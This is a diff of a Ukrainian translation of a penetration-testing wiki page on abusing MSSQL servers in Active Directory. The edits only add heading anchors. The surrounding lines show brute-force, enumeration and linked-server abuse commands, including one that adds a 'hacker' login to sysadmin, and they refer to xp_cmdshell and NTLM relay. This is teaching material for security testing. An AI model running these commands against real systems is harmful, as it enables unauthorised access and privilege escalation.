@@ -5,7 +5,7 @@
 
 ## <span class="translation-source-anchor" id="mssql-enumeration--discovery"></span>**Перерахування / виявлення MSSQL**
 
-### Python
+### <span class="translation-source-anchor" id="interactive-mode"></span><span class="translation-source-anchor" id="bruteforce-using-hashes-against-the-hosts-listed-on-the-hoststxt"></span><span class="translation-source-anchor" id="bruteforce-using-passwords-against-the-hosts-listed-on-the-hoststxt"></span><span class="translation-source-anchor" id="bruteforce-using-tickets-against-the-hosts-listed-on-the-hoststxt"></span><span class="translation-source-anchor" id="bruteforce-using-hashes-and-passwords-against-the-hosts-listed-on-the-hoststxt"></span><span class="translation-source-anchor" id="bruteforce-using-tickets-hashes-and-passwords-against-the-hosts-listed-on-the-hoststxt"></span><span class="translation-source-anchor" id="execute-code-using-custom-assembly-on-the-linked-server-dc01"></span><span class="translation-source-anchor" id="retrieving-password-from-the-linked-server-dc01"></span><span class="translation-source-anchor" id="executing-direct-query"></span><span class="translation-source-anchor" id="issuing-ntlm-relay-attack-on-the-local-server-with-custom-command"></span><span class="translation-source-anchor" id="issuing-ntlm-relay-attack-on-chain-id-2e9a3696-d8c2-4edd-9bcc-2908414eeb25"></span><span class="translation-source-anchor" id="issuing-ntlm-relay-attack-on-the-srv01-server"></span><span class="translation-source-anchor" id="executing-the-hostname-command-using-stored-procedures-on-the-linked-srv01-server-with-sp_oacreate-method"></span><span class="translation-source-anchor" id="executing-the-hostname-command-using-stored-procedures-on-the-linked-srv01-server"></span><span class="translation-source-anchor" id="executing-custom-assembly-on-the-current-server-with-windows-authentication-and-executing-hostname-command-on-the-srv01-linked-server"></span><span class="translation-source-anchor" id="executing-custom-assembly-on-the-current-server-with-windows-authentication-and-executing-hostname-command"></span><span class="translation-source-anchor" id="interactive-mode-with-2-depth-level-of-impersonations"></span>Python
 
 Інструмент [MSSQLPwner](https://github.com/ScorpionesLabs/MSSqlPwner) базується на Impacket. Він підтримує автентифікацію за допомогою квитків Kerberos і атаки через ланцюжки пов’язаних серверів.<sup>[[1]](#references)</sup>
 
@@ -81,7 +81,7 @@ mssqlpwner hosts.txt brute -ul users.txt -hl hashes.txt
 
 ```
 
-### <span class="translation-source-anchor" id="enumerating-from-the-network-without-domain-session"></span>Перерахування через мережу без доменного сеансу
+### <span class="translation-source-anchor" id="перерахування-з-мережі-без-доменної-сесії"></span><span class="translation-source-anchor" id="enumerating-from-the-network-without-domain-session"></span>Перерахування через мережу без доменного сеансу
 
 ```
 
@@ -116,7 +116,7 @@ Get-Content c:\temp\computers.txt | Get-SQLInstanceScanUDP –Verbose –Threads
 Get-SQLInstanceFile -FilePath C:\temp\instances.txt | Get-SQLConnectionTest -Verbose -Username test -Password test
 ```
 
-### <span class="translation-source-anchor" id="enumerating-from-inside-the-domain"></span>Перелік зсередини домену
+### <span class="translation-source-anchor" id="перерахування-зсередини-домену"></span><span class="translation-source-anchor" id="enumerating-from-inside-the-domain"></span>Перелік зсередини домену
 
 ```bash
 # Get local MSSQL instance (if any)
@@ -143,7 +143,7 @@ Get-SQLInstanceDomain | Get-SQLServerInfo -Verbose
 Get-SQLInstanceDomain | Get-SQLConnectionTest | ? { $_.Status -eq "Accessible" } | Get-SQLServerInfo
 ```
 
-## <span class="translation-source-anchor" id="mssql-basic-abuse"></span>Основні способи зловживання MSSQL
+## <span class="translation-source-anchor" id="базове-зловживання-mssql"></span><span class="translation-source-anchor" id="mssql-basic-abuse"></span>Основні способи зловживання MSSQL
 
 ### <span class="translation-source-anchor" id="access-db"></span>Доступ до БД
 
@@ -189,7 +189,7 @@ Invoke-SQLOSCmd -Instance "srv.sub.domain.local,1433" -Command "whoami" -RawResu
 ../../network-services-pentesting/pentesting-mssql-microsoft-sql-server/
 {{#endref}}
 
-## <span class="translation-source-anchor" id="mssql-trusted-links"></span>Довірені зв’язки MSSQL
+## <span class="translation-source-anchor" id="надійні-звязки-mssql"></span><span class="translation-source-anchor" id="mssql-trusted-links"></span>Довірені зв’язки MSSQL
 
 Якщо один екземпляр MSSQL довіряє іншому через конфігурацію пов’язаного сервера, користувач із достатніми правами може **скористатися цими довірчими відносинами, щоб виконувати запити на іншому екземплярі**. Такі зв’язки можна об’єднувати в ланцюжок і потенційно дістатися до неправильно налаштованого сервера, на якому користувач може виконувати команди.<sup>[[3]](#references)</sup>
 
@@ -249,7 +249,7 @@ msf> use exploit/windows/mssql/mssql_linkcrawler
 
 Metasploit намагається зловживати лише функцією `OPENQUERY()`. Якщо виконати команди через `OPENQUERY()` не вдається, спробуйте метод `EXECUTE` **вручну**, як описано нижче.<sup>[[4]](#references)</sup>
 
-### <span class="translation-source-anchor" id="manual---openquery"></span>Вручну — Openquery()
+### <span class="translation-source-anchor" id="вручну---openquery"></span><span class="translation-source-anchor" id="manual---openquery"></span>Вручну — Openquery()
 
 У **Linux** можна отримати консольну оболонку MSSQL за допомогою **sqsh** і **mssqlclient.py.**
 
@@ -259,7 +259,7 @@ _Увійдіть за допомогою автентифікації Windows:_
 
 ![Metasploit — вручну — Openquery(): вхід за допомогою автентифікації Windows](<../../images/image (808).png>)
 
-#### <span class="translation-source-anchor" id="find-trustable-links"></span>Знайдіть довірені зв’язки
+#### <span class="translation-source-anchor" id="пошук-надійних-звязків"></span><span class="translation-source-anchor" id="find-trustable-links"></span>Знайдіть довірені зв’язки
 
 ```sql
 select * from master..sysservers;
@@ -268,7 +268,7 @@ EXEC sp_linkedservers;
 
 ![Посібник — Openquery() — пошук довірених зв’язків: EXEC sp linkedservers;](<../../images/image (716).png>)
 
-#### <span class="translation-source-anchor" id="execute-queries-in-trustable-link"></span>Виконання запитів через довірений зв’язок
+#### <span class="translation-source-anchor" id="виконання-запитів-через-довірене-посилання"></span><span class="translation-source-anchor" id="execute-queries-in-trustable-link"></span>Виконання запитів через довірений зв’язок
 
 Виконуйте запити через зв’язок (наприклад, щоб знайти додаткові зв’язки в новому доступному екземплярі):
 
@@ -293,7 +293,7 @@ SELECT * FROM OPENQUERY("<computer1>", 'select * from openquery("<computer2>", '
 
 Якщо вам не вдається виконати дії, як-от `exec xp_cmdshell`, через `OPENQUERY()`, спробуйте метод `EXECUTE`.
 
-### <span class="translation-source-anchor" id="manual---execute"></span>Вручну — EXECUTE
+### <span class="translation-source-anchor" id="вручну---execute"></span><span class="translation-source-anchor" id="manual---execute"></span>Вручну — EXECUTE
 
 Ви також можете зловживати довіреними зв’язками за допомогою `EXECUTE`:
 
@@ -313,7 +313,7 @@ EXECUTE('EXECUTE(''sp_addsrvrolemember ''''hacker'''' , ''''sysadmin'''' '') AT 
 
 
 
-### <span class="translation-source-anchor" id="sccm-management-point-ntlm-relay-osd-secret-extraction"></span>NTLM-ретрансляція через точку керування SCCM (витягування секретів OSD)
+### <span class="translation-source-anchor" id="ntlm-relay-до-sccm-management-point-вилучення-секретів-osd"></span><span class="translation-source-anchor" id="sccm-management-point-ntlm-relay-osd-secret-extraction"></span>NTLM-ретрансляція через точку керування SCCM (витягування секретів OSD)
 Дізнайтеся, як можна використати стандартні ролі SQL **точок керування** SCCM, щоб отримати секрети облікового запису доступу до мережі та послідовності завдань безпосередньо з бази даних сайту:
 
 {{#ref}}
